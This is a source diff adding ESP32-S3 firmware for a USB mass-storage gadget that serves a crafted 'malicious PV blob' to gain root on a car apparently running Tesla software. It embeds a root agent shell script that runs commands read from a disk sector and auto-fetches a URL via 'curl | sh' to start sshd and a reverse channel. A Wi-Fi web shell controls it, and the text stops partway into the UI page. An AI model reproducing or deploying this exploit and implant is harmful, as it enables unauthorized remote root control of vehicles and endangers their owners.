@@ -1,0 +1,1102 @@
+/*
+ * ESP32-S3 USB Mass Storage gadget for usblvm2 B_66030 + root command channel.
+ * Based on rapRabbit/esp32-lvm-gadget (esp32-lvm-gadget.ino + usb_blob_cmd.h, B_66030 unchanged).
+ *
+ * Changes in this build:
+ *   - Wi-Fi AP+STA: keeps the "lvm-gadget" AP and optionally joins a home Wi-Fi router
+ *     (SSID/pass stored in NVS, configured from the /ui page or POST /config). The STA IP
+ *     is reported in "/" and via mDNS "lvm-gadget.local", so the PC tool can reach this
+ *     gadget from the same LAN as the car.
+ *   - Token auth for control endpoints (/cmd, /out, /reset, /config): requests coming from
+ *     the AP subnet 192.168.4.0/24 are trusted; requests arriving via STA must carry
+ *     ?t=TOKEN or header X-Gadget-Token. Token is generated on first boot, stored in NVS,
+ *     shown on the AP UI and via GET /token (AP clients only).
+ *   - Agent script (served at LBA 131072) is single-instance (pid lock) and remembers the
+ *     last executed command id (persisted on the car in /home/tesla/.lvmagent.last and in
+ *     the scratch dir), so USB re-enumeration / another udev pvscan trigger cannot re-run
+ *     the previous command.
+ *   - v2 (auto root/SSH chain):
+ *     F1 STA link supervisor (reconnect every 10s while disconnected);
+ *     F2 server.collectHeaders so X-Gadget-Token header auth works;
+ *     F3 agent auto-fetches NVS "fixip_url" right after root (curl | sh) to bring up sshd+revwatch;
+ *     F4 POST /config?fixip=<url> stores fixip_url (chars [A-Za-z0-9._~:/?&=%+-], max 200);
+ *     F5 agent auto-detects the 128MiB block device (sdX size == 262144 sectors) and re-picks it;
+ *     F6 agent heartbeat tracking (writes to LBA 131400..131460) + mediaPresent re-enumeration
+ *        retry (max 6, growing backoff) when the car scanned but no agent is polling;
+ *     F7 "/" telemetry adds agent_alive, last_agent_age, fixip_set, replug_count, sta_ssid;
+ *     F8 GET /scan (privileged) returns nearby 2.4GHz Wi-Fi list; /ui has a Wi-Fi connect
+ *        interface (scan -> pick SSID -> password -> connect) for arbitrary hotspots, not
+ *        just the compile-time default.
+ *
+ * Virtual disk layout (128 MiB = 262144 x 512 B):
+ *   LBA 0..20        malicious PV blob (loader in sector 0, metadata B_66030)
+ *   LBA 131072..     agent shell script (16 sectors, served to the loader)
+ *   LBA 131200       command sector (served from RAM, written via HTTP /cmd)
+ *   LBA 131264..     command output (written by root agent, captured into RAM, 32 sectors)
+ *   LBA 131328       command status (written by root agent, captured into RAM)
+ *   LBA 131400..     agent progress flags (written, ignored)
+ *
+ * HTTP (AP lvm-gadget / lvmtest123 @ 192.168.4.1, plus STA if configured):
+ *   GET  /            telemetry + Wi-Fi JSON
+ *   GET  /events      SCSI event log
+ *   GET  /cmd?x=...   set a command (or POST raw body); returns id        [privileged]
+ *   GET  /out         status + output of current command                  [privileged]
+ *   GET  /ui          minimal web shell (token auto-filled on AP)
+ *   GET  /reset       clear telemetry counters                            [privileged]
+ *   POST /config      ssid= pass= [token=] [gen_token=1] [forget=1]       [privileged]
+ *   GET  /token       current control token (AP clients only)
+ *
+ *   privileged = AP client (192.168.4.x) OR valid token (?t= / X-Gadget-Token)
+ */
+
+#include <Arduino.h>
+#include <stdio.h>
+#include <string.h>
+#include <ctype.h>
+#include <freertos/FreeRTOS.h>
+#include <freertos/task.h>
+#include "USB.h"
+#include "USBMSC.h"
+#include <WiFi.h>
+#include <WebServer.h>
+#include <Preferences.h>
+#include <ESPmDNS.h>
+#include <esp_system.h>
+#include "usb_blob_cmd.h"
+
+#if defined(ARDUINO_USB_MODE) && (ARDUINO_USB_MODE == 1)
+#error "Tools -> USB Mode must be 'USB-OTG (TinyUSB)'; Hardware CDC/JTAG mode cannot run USBMSC."
+#endif
+
+static const uint32_t SECTOR_SIZE = 512;
+static const uint32_t BLOCK_COUNT = 262144;   // 128 MiB
+
+static const uint32_t AGENT_LBA = 131072;
+static const uint32_t AGENT_MAX = 8192;
+static const uint32_t CMD_LBA   = 131200;
+static const uint32_t OUT_LBA   = 131264;
+static const uint32_t OUT_MAX   = 16384;
+static const uint32_t STAT_LBA  = 131328;
+
+static const char *AP_SSID   = "lvm-gadget";
+static const char *AP_PASS   = "lvmtest123";
+static const char *MDNS_NAME = "lvm-gadget";   // http://lvm-gadget.local/
+
+// ---- Compile-time provisioning defaults (baked into the image for zero-touch) ----
+// Used only when the matching NVS key does not exist yet (fresh flash / -Full).
+// Any value stored via POST /config (NVS) takes precedence. To clear a default at
+// runtime, store an empty string via /config (that key then exists with "").
+#define DEFAULT_STA_SSID  ""   // optional: your 2.4GHz hotspot SSID (empty = configure via /ui or /config)
+#define DEFAULT_STA_PASS  ""   // optional: hotspot password
+#define DEFAULT_FIXIP_URL ""   // optional: e.g. "http://192.168.1.100:8000/fixip.sh?t=YOUR_FIXIP_TOKEN"
+#define DEFAULT_TOKEN     ""   // optional: control token (empty = random token generated on first boot)
+#define FW_TAG            "v2f8"
+
+USBMSC MSC;
+WebServer server(80);
+Preferences g_prefs;
+
+static String g_token;        // control token (NVS "token")
+static String g_sta_ssid;     // STA SSID (NVS "ssid"), empty = AP only
+static String g_sta_pass;     // STA password (NVS "pass")
+static String g_fixip_url;    // NVS "fixip_url": agent auto-fetches this URL right after root
+
+static char g_agent_buf[AGENT_MAX + 1];   // AGENT_SCRIPT with {{FIXIP_URL}} substituted
+static uint32_t g_agent_last_ms = 0;      // last agent heartbeat write (LBA 131400..131460)
+static uint32_t g_replug_count = 0;       // MSC mediaPresent re-enumeration attempts
+static uint32_t g_last_replug_try = 0;
+static uint32_t g_sta_last_try = 0;
+
+static const char AGENT_SCRIPT[] = R"AGENT(#!/bin/sh
+PATH=/usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin
+export PATH
+D="${D:-/dev/sda}"
+pick_d() {
+  for b in /sys/block/sd*; do
+    [ -f "$b/size" ] || continue
+    [ "$(cat "$b/size" 2>/dev/null)" = "262144" ] || continue
+    n=${b##*/}
+    if [ -b "/dev/$n" ]; then D="/dev/$n"; return 0; fi
+  done
+  return 1
+}
+[ -b "$D" ] || pick_d || D=/dev/sda
+export D
+printf X | dd of="$D" bs=512 seek=131400 conv=notrunc,sync,fsync 2>/dev/null
+T=""
+for d in /run/lvm /run /dev/shm /tmp /root /var/run; do
+  [ -d "$d" ] || continue
+  ( : > "$d/.lvmt" ) 2>/dev/null || continue
+  rm -f "$d/.lvmt" 2>/dev/null
+  T="$d"; break
+done
+for d in /run/lvm /run /dev/shm /tmp /root /var/run; do
+  p="$d/.lvmagent.pid"
+  [ -f "$p" ] || continue
+  old=$(cat "$p" 2>/dev/null)
+  if [ -n "$old" ] && [ "$old" != "$$" ] && kill -0 "$old" 2>/dev/null; then
+    exit 0
+  fi
+done
+[ -n "$T" ] && echo $$ > "$T/.lvmagent.pid" 2>/dev/null
+printf A | dd of="$D" bs=512 seek=131408 conv=notrunc,sync,fsync 2>/dev/null
+UF="{{FIXIP_URL}}"
+if [ -n "$UF" ]; then
+  ( curl -fsS -m 6 "$UF" 2>/dev/null | /bin/sh ) >/dev/null 2>&1 &
+fi
+last=""
+for f in /home/tesla/.lvmagent.last /run/lvm/.lvmagent.last /tmp/.lvmagent.last; do
+  [ -f "$f" ] || continue
+  last=$(cat "$f" 2>/dev/null)
+  [ -n "$last" ] && break
+done
+nl='
+'
+i=0
+while true; do
+  i=$((i+1))
+  if [ $((i % 15)) -eq 0 ]; then
+    if [ ! -b "$D" ] || [ "$(cat /sys/block/${D##*/}/size 2>/dev/null)" != "262144" ]; then
+      pick_d || true
+    fi
+  fi
+  [ -x /sbin/blockdev ] && /sbin/blockdev --flushbufs "$D" 2>/dev/null
+  sec=$(dd if="$D" bs=512 skip=131200 count=1 iflag=direct 2>/dev/null)
+  printf 1 | dd of="$D" bs=512 seek=131416 conv=notrunc,sync,fsync 2>/dev/null
+  id=${sec%%"$nl"*}
+  if [ -n "$id" ] && [ "$id" != "$last" ]; then
+    printf 2 | dd of="$D" bs=512 seek=131424 conv=notrunc,sync,fsync 2>/dev/null
+    cmd=${sec#*"$nl"}
+    if [ -n "$T" ]; then
+      /bin/sh -c "$cmd" > "$T/.lvm.out" 2>&1
+      rc=$?
+      printf 3 | dd of="$D" bs=512 seek=131432 conv=notrunc,sync,fsync 2>/dev/null
+      dd if="$T/.lvm.out" of="$D" bs=512 seek=131264 count=32 conv=notrunc,sync,fsync 2>/dev/null
+    else
+      out=$(/bin/sh -c "$cmd" 2>&1)
+      rc=$?
+      printf 3 | dd of="$D" bs=512 seek=131432 conv=notrunc,sync,fsync 2>/dev/null
+      [ -z "$out" ] || printf '%s' "$out" | dd of="$D" bs=512 seek=131264 count=32 conv=notrunc,sync,fsync 2>/dev/null
+    fi
+    printf 4 | dd of="$D" bs=512 seek=131440 conv=notrunc,sync,fsync 2>/dev/null
+    printf '%s %s\n' "$id" "$rc" | dd of="$D" bs=512 seek=131328 conv=notrunc,sync,fsync 2>/dev/null
+    printf 5 | dd of="$D" bs=512 seek=131448 conv=notrunc,sync,fsync 2>/dev/null
+    last="$id"
+    [ -n "$T" ] && printf '%s' "$last" > "$T/.lvmagent.last" 2>/dev/null
+    printf '%s' "$last" > /home/tesla/.lvmagent.last 2>/dev/null
+  fi
+  sleep 1
+done
+)AGENT";
+
+static portMUX_TYPE g_mux = portMUX_INITIALIZER_UNLOCKED;
+
+struct Event {
+  uint32_t ms;
+  uint32_t lba;
+  uint32_t len;
+  uint16_t off;
+  uint8_t  op;    // 'R' read, 'W' write, 'S' start/stop
+  uint8_t  arg;
+};
+static const int EV_MAX = 160;
+static Event g_ev[EV_MAX];
+static int g_ev_head = 0;
+static int g_ev_count = 0;
+
+static uint32_t g_reads = 0;
+static uint32_t g_writes = 0;
+static uint32_t g_first_read_lba = 0xffffffffu;
+static bool g_read_sector0 = false;
+static bool g_read_label = false;
+static bool g_read_mda = false;
+static bool g_read_other = false;
+static bool g_startstop = false;
+
+static size_t g_agent_len = 0;
+static uint8_t g_cmd_sector[SECTOR_SIZE];
+static uint32_t g_cmd_id = 0;
+static uint8_t g_out[OUT_MAX];
+static volatile uint32_t g_out_len = 0;
+static uint8_t g_stat[SECTOR_SIZE];
+static volatile uint32_t g_stat_len = 0;
+static uint8_t g_out_view[OUT_MAX + 1];
+static char g_stat_view[SECTOR_SIZE + 1];
+
+static void push_event_locked(uint8_t op, uint32_t lba, uint32_t len, uint16_t off, uint8_t arg) {
+  Event &e = g_ev[g_ev_head];
+  e.ms  = (uint32_t)millis();
+  e.lba = lba;
+  e.len = len;
+  e.off = off;
+  e.op  = op;
+  e.arg = arg;
+  g_ev_head = (g_ev_head + 1) % EV_MAX;
+  if (g_ev_count < EV_MAX) {
+    g_ev_count++;
+  }
+}
+
+// ------------------------- USB MSC callbacks -------------------------
+
+static int32_t msc_read(uint32_t lba, uint32_t offset, void *buffer, uint32_t bufsize) {
+  uint8_t *out = (uint8_t *)buffer;
+  uint64_t pos = (uint64_t)lba * SECTOR_SIZE + offset;
+  uint64_t end = pos + bufsize;
+
+  memset(out, 0, bufsize);
+
+  if (pos < USB_BLOB_CMD_LEN) {
+    uint64_t n = USB_BLOB_CMD_LEN - pos;
+    if (n > bufsize) n = bufsize;
+    memcpy(out, usb_blob_cmd + (size_t)pos, (size_t)n);
+  }
+
+  uint64_t ao = (uint64_t)AGENT_LBA * SECTOR_SIZE;
+  if (g_agent_len && pos < ao + g_agent_len && end > ao) {
+    uint64_t a = (pos > ao) ? pos : ao;
+    uint64_t b = (end < ao + g_agent_len) ? end : (ao + g_agent_len);
+    memcpy(out + (size_t)(a - pos), (const uint8_t *)g_agent_buf + (size_t)(a - ao), (size_t)(b - a));
+  }
+
+  uint64_t co = (uint64_t)CMD_LBA * SECTOR_SIZE;
+  if (pos < co + sizeof(g_cmd_sector) && end > co) {
+    uint64_t a = (pos > co) ? pos : co;
+    uint64_t b = (end < co + sizeof(g_cmd_sector)) ? end : (co + sizeof(g_cmd_sector));
+    portENTER_CRITICAL(&g_mux);
+    memcpy(out + (size_t)(a - pos), g_cmd_sector + (size_t)(a - co), (size_t)(b - a));
+    portEXIT_CRITICAL(&g_mux);
+  }
+
+  bool s0  = (pos < 1ULL * SECTOR_SIZE) && (end > 0);
+  bool lab = (pos < 2ULL * SECTOR_SIZE) && (end > 1ULL * SECTOR_SIZE);
+  bool mda = (pos < 21ULL * SECTOR_SIZE) && (end > 8ULL * SECTOR_SIZE);
+  bool oth = (end > 21ULL * SECTOR_SIZE);
+
+  portENTER_CRITICAL(&g_mux);
+  g_reads++;
+  if (g_first_read_lba == 0xffffffffu) {
+    g_first_read_lba = lba;
+  }
+  g_read_sector0 |= s0;
+  g_read_label   |= lab;
+  g_read_mda     |= mda;
+  g_read_other   |= oth;
+  push_event_locked('R', lba, bufsize, (uint16_t)offset, 0);
+  portEXIT_CRITICAL(&g_mux);
+
+  return (int32_t)bufsize;
+}
+
+static int32_t msc_write(uint32_t lba, uint32_t offset, uint8_t *buffer, uint32_t bufsize) {
+  uint64_t pos = (uint64_t)lba * SECTOR_SIZE + offset;
+  uint64_t end = pos + bufsize;
+
+  portENTER_CRITICAL(&g_mux);
+  g_writes++;
+  // Agent heartbeat: the agent writes progress flags at LBA 131400..131448 every poll.
+  if (lba >= 131400u && lba <= 131460u) {
+    g_agent_last_ms = millis();
+  }
+
+  uint64_t oo = (uint64_t)OUT_LBA * SECTOR_SIZE;
+  if (pos < oo + OUT_MAX && end > oo) {
+    uint64_t a = (pos > oo) ? pos : oo;
+    uint64_t b = (end < oo + OUT_MAX) ? end : (oo + OUT_MAX);
+    memcpy(g_out + (size_t)(a - oo), buffer + (size_t)(a - pos), (size_t)(b - a));
+    if ((uint32_t)(b - oo) > g_out_len) {
+      g_out_len = (uint32_t)(b - oo);
+    }
+  }
+
+  uint64_t so = (uint64_t)STAT_LBA * SECTOR_SIZE;
+  if (pos < so + SECTOR_SIZE && end > so) {
+    uint64_t a = (pos > so) ? pos : so;
+    uint64_t b = (end < so + SECTOR_SIZE) ? end : (so + SECTOR_SIZE);
+    memcpy(g_stat + (size_t)(a - so), buffer + (size_t)(a - pos), (size_t)(b - a));
+    if ((uint32_t)(b - so) > g_stat_len) {
+      g_stat_len = (uint32_t)(b - so);
+    }
+  }
+
+  push_event_locked('W', lba, bufsize, (uint16_t)offset, 0);
+  portEXIT_CRITICAL(&g_mux);
+
+  return (int32_t)bufsize;
+}
+
+static bool msc_start_stop(uint8_t power_condition, bool start, bool load_eject) {
+  portENTER_CRITICAL(&g_mux);
+  g_startstop = true;
+  push_event_locked('S', (uint32_t)power_condition, 0, 0,
+                    (uint8_t)((start ? 1u : 0u) | (load_eject ? 2u : 0u)));
+  portEXIT_CRITICAL(&g_mux);
+  return true;
+}
+
+// ------------------------- config / auth helpers -------------------------
+
+static String gen_token() {
+  char b[17];
+  snprintf(b, sizeof(b), "%08lx%08lx", (unsigned long)esp_random(), (unsigned long)esp_random());
+  return String(b);
+}
+
+static bool valid_token(const String &t) {
+  if (t.length() < 8 || t.length() > 32) return false;
+  for (size_t i = 0; i < t.length(); i++) {
+    char c = t[i];
+    if (!(isalnum((unsigned char)c) || c == '-' || c == '_')) return false;
+  }
+  return true;
+}
+
+static bool valid_fixip_url(const String &u) {
+  if (u.length() == 0) return true;
+  if (u.length() > 200) return false;
+  for (size_t i = 0; i < u.length(); i++) {
+    char c = u[i];
+    if (!(isalnum((unsigned char)c) || strchr("-._~:/?&=%+", c)) ) return false;
+  }
+  return true;
+}
+
+static void rebuild_agent_script() {
+  String s = AGENT_SCRIPT;
+  s.replace("{{FIXIP_URL}}", g_fixip_url);
+  size_t n = s.length();
+  if (n > AGENT_MAX) n = AGENT_MAX;
+  memcpy(g_agent_buf, s.c_str(), n);
+  g_agent_buf[n] = 0;
+  g_agent_len = n;
+}
+
+static void load_config() {
+  g_prefs.begin("lvm-gadget", false);
+  g_token = g_prefs.isKey("token") ? g_prefs.getString("token", "") : String(DEFAULT_TOKEN);
+  if (g_token.length() < 8) {
+    g_token = gen_token();
+    g_prefs.putString("token", g_token);
+  }
+  g_sta_ssid = g_prefs.isKey("ssid") ? g_prefs.getString("ssid", "") : String(DEFAULT_STA_SSID);
+  g_sta_pass = g_prefs.isKey("pass") ? g_prefs.getString("pass", "") : String(DEFAULT_STA_PASS);
+  g_fixip_url = g_prefs.isKey("fixip_url") ? g_prefs.getString("fixip_url", "") : String(DEFAULT_FIXIP_URL);
+  if (!valid_fixip_url(g_fixip_url)) g_fixip_url = "";
+}
+
+static bool is_ap_client() {
+  IPAddress ip = server.client().remoteIP();
+  return (ip[0] == 192 && ip[1] == 168 && ip[2] == 4);
+}
+
+static bool token_ok() {
+  if (g_token.length() < 8) return false;
+  String t = server.hasArg("t") ? server.arg("t") : String("");
+  if (t.length() == 0 && server.hasHeader("X-Gadget-Token")) {
+    t = server.header("X-Gadget-Token");
+  }
+  return t.length() > 0 && t == g_token;
+}
+
+static bool privileged() {
+  return is_ap_client() || token_ok();
+}
+
+static bool require_privileged() {
+  if (privileged()) return true;
+  server.send(403, "text/plain", "forbidden: token required (?t=TOKEN or X-Gadget-Token)\n");
+  return false;
+}
+
+static String json_escape(const String &s) {
+  String o;
+  o.reserve(s.length() + 8);
+  for (size_t i = 0; i < s.length(); i++) {
+    char c = s[i];
+    if (c == '"' || c == '\\') {
+      o += '\\';
+      o += c;
+    } else if ((unsigned char)c < 0x20) {
+      char b[8];
+      snprintf(b, sizeof(b), "\\u%04x", (unsigned char)c);
+      o += b;
+    } else {
+      o += c;
+    }
+  }
+  return o;
+}
+
+// ------------------------- HTTP handlers -------------------------
+
+static void handleRoot() {
+  char buf[768];
+  uint32_t reads, writes, first_lba, cmd_id, out_len, agent_last, replug_n;
+  bool s0, lab, mda, oth, ss;
+
+  portENTER_CRITICAL(&g_mux);
+  reads = g_reads;
+  writes = g_writes;
+  first_lba = g_first_read_lba;
+  cmd_id = g_cmd_id;
+  out_len = g_out_len;
+  s0 = g_read_sector0;
+  lab = g_read_label;
+  mda = g_read_mda;
+  oth = g_read_other;
+  ss = g_startstop;
+  agent_last = g_agent_last_ms;
+  replug_n = g_replug_count;
+  portEXIT_CRITICAL(&g_mux);
+
+  bool sta_up = (WiFi.status() == WL_CONNECTED);
+  String sta_ip = sta_up ? WiFi.localIP().toString() : String("0.0.0.0");
+  String ap_ip = WiFi.softAPIP().toString();
+  int rssi = sta_up ? WiFi.RSSI() : 0;
+  uint32_t now_ms = millis();
+  bool agent_alive = (agent_last != 0) && ((uint32_t)(now_ms - agent_last) < 6000u);
+  uint32_t agent_age = (agent_last != 0) ? ((uint32_t)(now_ms - agent_last) / 1000u) : 0xffffffffu;
+
+  snprintf(buf, sizeof(buf),
+           "{\"img\":\"B_66030\",\"reads\":%lu,\"writes\":%lu,\"read_sector0\":%s,"
+           "\"read_label\":%s,\"read_mda\":%s,\"read_other\":%s,\"startstop\":%s,"
+           "\"first_read_lba\":%lu,\"cmd_id\":%lu,\"out_len\":%lu,"
+           "\"ap_ip\":\"%s\",\"sta_connected\":%s,\"sta_ip\":\"%s\",\"rssi\":%d,"
+           "\"host\":\"%s.local\",\"uptime\":%lu,"
+           "\"agent_alive\":%s,\"last_agent_age\":%lu,\"fixip_set\":%s,\"replug_count\":%lu}",
+           (unsigned long)reads, (unsigned long)writes,
+           s0 ? "true" : "false", lab ? "true" : "false",
+           mda ? "true" : "false", oth ? "true" : "false",
+           ss ? "true" : "false",
+           (unsigned long)first_lba, (unsigned long)cmd_id, (unsigned long)out_len,
+           ap_ip.c_str(), sta_up ? "true" : "false", sta_ip.c_str(), rssi,
+           MDNS_NAME, (unsigned long)(now_ms / 1000),
+           agent_alive ? "true" : "false", (unsigned long)agent_age,
+           g_fixip_url.length() ? "true" : "false", (unsigned long)replug_n);
+  String outj(buf);
+  outj.remove(outj.length() - 1);
+  outj += ",\"sta_ssid\":\"";
+  outj += json_escape(g_sta_ssid);
+  outj += "\",\"fw\":\"" FW_TAG "\"}";
+  server.send(200, "application/json", outj);
+}
+
+static Event g_snap[EV_MAX];
+
+static void handleEvents() {
+  int n, head;
+  portENTER_CRITICAL(&g_mux);
+  memcpy(g_snap, g_ev, sizeof(g_snap));
+  n = g_ev_count;
+  head = g_ev_head;
+  portEXIT_CRITICAL(&g_mux);
+
+  String out;
+  out.reserve((size_t)n * 40 + 16);
+  int start = (head - n + EV_MAX) % EV_MAX;
+  for (int i = 0; i < n; i++) {
+    const Event &e = g_snap[(start + i) % EV_MAX];
+    if (e.op == 'S') {
+      out += "S ms=";
+      out += String(e.ms);
+      out += " power=";
+      out += String(e.lba);
+      out += " start=";
+      out += String(e.arg & 1);
+      out += " eject=";
+      out += String((e.arg >> 1) & 1);
+      out += "\n";
+    } else {
+      out += (char)e.op;
+      out += " ms=";
+      out += String(e.ms);
+      out += " lba=";
+      out += String(e.lba);
+      out += " off=";
+      out += String(e.off);
+      out += " len=";
+      out += String(e.len);
+      out += "\n";
+    }
+  }
+  server.send(200, "text/plain", out);
+}
+
+static void handleCmd() {
+  if (!require_privileged()) return;
+  String cmd = server.arg("x");
+  if (cmd.length() == 0) {
+    cmd = server.arg("plain");
+  }
+  if (cmd.length() == 0) {
+    server.send(400, "text/plain", "usage: /cmd?x=CMD or POST body\n");
+    return;
+  }
+  if (cmd.length() > 480) {
+    cmd = cmd.substring(0, 480);
+  }
+
+  uint32_t id = esp_random();
+  if (id == 0) id = 1;
+
+  char idbuf[24];
+  int n = snprintf(idbuf, sizeof(idbuf), "%lu\n", (unsigned long)id);
+
+  portENTER_CRITICAL(&g_mux);
+  g_cmd_id = id;
+  memset(g_cmd_sector, ' ', sizeof(g_cmd_sector));
+  int off = 0;
+  for (int i = 0; i < n && off < (int)SECTOR_SIZE; i++) {
+    g_cmd_sector[off++] = (uint8_t)idbuf[i];
+  }
+  for (size_t i = 0; i < cmd.length() && off < (int)SECTOR_SIZE; i++) {
+    g_cmd_sector[off++] = (uint8_t)cmd[i];
+  }
+  memset(g_out, 0, sizeof(g_out));
+  g_out_len = 0;
+  memset(g_stat, 0, sizeof(g_stat));
+  g_stat_len = 0;
+  portEXIT_CRITICAL(&g_mux);
+
+  char resp[64];
+  snprintf(resp, sizeof(resp), "ok id=%lu len=%u\n",
+           (unsigned long)id, (unsigned)cmd.length());
+  server.send(200, "text/plain", resp);
+}
+
+static void handleOut() {
+  if (!require_privileged()) return;
+  uint32_t id, olen, slen;
+  portENTER_CRITICAL(&g_mux);
+  id = g_cmd_id;
+  olen = g_out_len;
+  if (olen > OUT_MAX) olen = OUT_MAX;
+  memcpy(g_out_view, g_out, olen);
+  slen = g_stat_len;
+  if (slen > SECTOR_SIZE) slen = SECTOR_SIZE;
+  memcpy(g_stat_view, g_stat, slen);
+  portEXIT_CRITICAL(&g_mux);
+
+  g_out_view[olen] = 0;
+  g_stat_view[slen] = 0;
+
+  while (olen > 0 && g_out_view[olen - 1] == 0) olen--;
+  g_out_view[olen] = 0;
+  while (slen > 0 && g_stat_view[slen - 1] == 0) slen--;
+  g_stat_view[slen] = 0;
+
+  unsigned long sid = 0;
+  int rc = 0;
+  bool done = false;
+  if (slen > 0 && sscanf(g_stat_view, "%lu %d", &sid, &rc) == 2 && sid == id) {
+    done = true;
+  }
+
+  char hdr[160];
+  snprintf(hdr, sizeof(hdr), "STATUS=%s\nID=%lu\nRC=%d\nLEN=%u\n---\n",
+           done ? "done" : "pending", (unsigned long)id, rc, (unsigned)olen);
+  String resp(hdr);
+  if (olen > 0) {
+    resp += (const char *)g_out_view;
+  }
+  server.send(200, "text/plain", resp);
+}
+
+static void handleToken() {
+  if (!is_ap_client() && !token_ok()) {
+    server.send(403, "text/plain", "forbidden: token endpoint is AP-only\n");
+    return;
+  }
+  server.send(200, "text/plain", g_token + "\n");
+}
+
+static void handleConfig() {
+  if (!require_privileged()) return;
+
+  bool forget = server.hasArg("forget") && server.arg("forget") != "0" && server.arg("forget") != "false";
+  bool gen = server.hasArg("gen_token") && server.arg("gen_token") != "0" && server.arg("gen_token") != "false";
+
+  if (forget) {
+    g_sta_ssid = "";
+    g_sta_pass = "";
+    g_prefs.putString("ssid", "");
+    g_prefs.putString("pass", "");
+    WiFi.disconnect(false, false);
+  } else if (server.hasArg("ssid") && server.arg("ssid").length() > 0) {
+    String ssid = server.arg("ssid");
+    String pass = server.hasArg("pass") ? server.arg("pass") : g_sta_pass;
+    if (ssid.length() > 32) {
+      server.send(400, "application/json", "{\"ok\":false,\"error\":\"ssid too long\"}\n");
+      return;
+    }
+    if (pass.length() > 64) {
+      server.send(400, "application/json", "{\"ok\":false,\"error\":\"password too long\"}\n");
+      return;
+    }
+    g_sta_ssid = ssid;
+    g_sta_pass = pass;
+    g_prefs.putString("ssid", g_sta_ssid);
+    g_prefs.putString("pass", g_sta_pass);
+    WiFi.disconnect(false, false);
+    WiFi.begin(g_sta_ssid.c_str(), g_sta_pass.length() ? g_sta_pass.c_str() : NULL);
+  }
+
+  if (gen) {
+    g_token = gen_token();
+    g_prefs.putString("token", g_token);
+  } else if (server.hasArg("token") && server.arg("token").length() > 0) {
+    String nt = server.arg("token");
+    if (!valid_token(nt)) {
+      server.send(400, "application/json",
+                  "{\"ok\":false,\"error\":\"token must be 8..32 chars [A-Za-z0-9_-]\"}\n");
+      return;
+    }
+    g_token = nt;
+    g_prefs.putString("token", g_token);
+  }
+
+  if (server.hasArg("fixip")) {
+    String u = server.arg("fixip");
+    if (!valid_fixip_url(u)) {
+      server.send(400, "application/json",
+                  "{\"ok\":false,\"error\":\"invalid fixip url (max 200 chars, [A-Za-z0-9._~:/?&=%+-])\"}\n");
+      return;
+    }
+    g_fixip_url = u;
+    g_prefs.putString("fixip_url", u);   // store even when empty: empty overrides the compile-time default
+    rebuild_agent_script();
+  }
+
+  bool up = (WiFi.status() == WL_CONNECTED);
+  String out;
+  out.reserve(260);
+  out += "{\"ok\":true,\"sta_connected\":";
+  out += up ? "true" : "false";
+  out += ",\"sta_ip\":\"";
+  out += up ? WiFi.localIP().toString() : String("0.0.0.0");
+  out += "\",\"ssid\":\"";
+  out += json_escape(g_sta_ssid);
+  out += "\",\"fixip_set\":";
+  out += g_fixip_url.length() ? "true" : "false";
+  out += ",\"token\":\"";
+  out += g_token;
+  out += "\"}\n";
+  server.send(200, "application/json", out);
+}
+
+static void handleReset() {
+  if (!require_privileged()) return;
+  portENTER_CRITICAL(&g_mux);
+  g_reads = 0;
+  g_writes = 0;
+  g_first_read_lba = 0xffffffffu;
+  g_read_sector0 = false;
+  g_read_label = false;
+  g_read_mda = false;
+  g_read_other = false;
+  g_startstop = false;
+  g_ev_head = 0;
+  g_ev_count = 0;
+  portEXIT_CRITICAL(&g_mux);
+  server.send(200, "text/plain", "reset\n");
+}
+
+// ---- F8: Wi-Fi scan for the /ui connect page (async start + poll, non-blocking) ----
+// GET /scan?start=1  -> start async scan: {ok, started, raw}
+// GET /scan          -> {ok:true,status:"running"} | {ok:true,status:"done",count,raw,networks:[..]}
+//                       | {ok:false,status:"failed",raw:<WIFI_SCAN_FAILED -2>}
+// (A blocking scanNetworks() in AP+STA mode blocks the loop several seconds while the
+//  softAP is off-channel, which can drop the AP client that is asking for the scan.)
+struct NetItem { String ssid; int32_t rssi; int sec; int ch; };
+
+static void handleScan() {
+  if (!require_privileged()) return;
+  bool start = server.hasArg("start") && server.arg("start") != "0";
+  if (start) {
+    WiFi.scanDelete();
+    int r = WiFi.scanNetworks(true, true);   // async=true, show_hidden=true
+    String o;
+    o.reserve(80);
+    o += "{\"ok\":true,\"started\":";
+    o += (r == WIFI_SCAN_RUNNING || r >= 0) ? "true" : "false";
+    o += ",\"raw\":";
+    o += String(r);
+    o += "}";
+    server.send(200, "application/json", o);
+    return;
+  }
+  int16_t st = WiFi.scanComplete();
+  if (st == WIFI_SCAN_RUNNING) {
+    server.send(200, "application/json", "{\"ok\":true,\"status\":\"running\"}");
+    return;
+  }
+  if (st < 0) {
+    String o = "{\"ok\":false,\"status\":\"failed\",\"raw\":";
+    o += String((int)st);
+    o += "}";
+    server.send(200, "application/json", o);
+    return;
+  }
+  NetItem nets[24];
+  int cnt = 0;
+  for (int i = 0; i < (int)st; i++) {
+    String ssid = WiFi.SSID(i);
+    if (ssid.length() == 0) continue;
+    int32_t rssi = WiFi.RSSI(i);
+    int sec = (int)WiFi.encryptionType(i);
+    int ch = (int)WiFi.channel(i);
+    bool found = false;
+    for (int k = 0; k < cnt; k++) {
+      if (nets[k].ssid == ssid) {
+        found = true;
+        if (rssi > nets[k].rssi) { nets[k].rssi = rssi; nets[k].sec = sec; nets[k].ch = ch; }
+        break;
+      }
+    }
+    if (!found && cnt < 24) {
+      nets[cnt].ssid = ssid;
+      nets[cnt].rssi = rssi;
+      nets[cnt].sec = sec;
+      nets[cnt].ch = ch;
+      cnt++;
+    }
+  }
+  WiFi.scanDelete();
+  for (int a = 0; a < cnt; a++) {
+    for (int b = a + 1; b < cnt; b++) {
+      if (nets[b].rssi > nets[a].rssi) {
+        NetItem t = nets[a]; nets[a] = nets[b]; nets[b] = t;
+      }
+    }
+  }
+  String out;
+  out.reserve(900);
+  out += "{\"ok\":true,\"status\":\"done\",\"count\":";
+  out += String(cnt);
+  out += ",\"raw\":";
+  out += String((int)st);
+  out += ",\"networks\":[";
+  for (int i = 0; i < cnt; i++) {
+    if (i) out += ",";
+    out += "{\"ssid\":\"";
+    out += json_escape(nets[i].ssid);
+    out += "\",\"rssi\":";
+    out += String(nets[i].rssi);
+    out += ",\"sec\":";
+    out += String(nets[i].sec);
+    out += ",\"ch\":";
+    out += String(nets[i].ch);
+    out += "}";
+  }
+  out += "]}";
+  server.send(200, "application/json", out);
+}
+
+static const char UI_PAGE[] = R"HTML(<!doctype html>
+<html><head><meta charset="utf-8"><meta name="viewport" content="width=device-width,initial-scale=1">
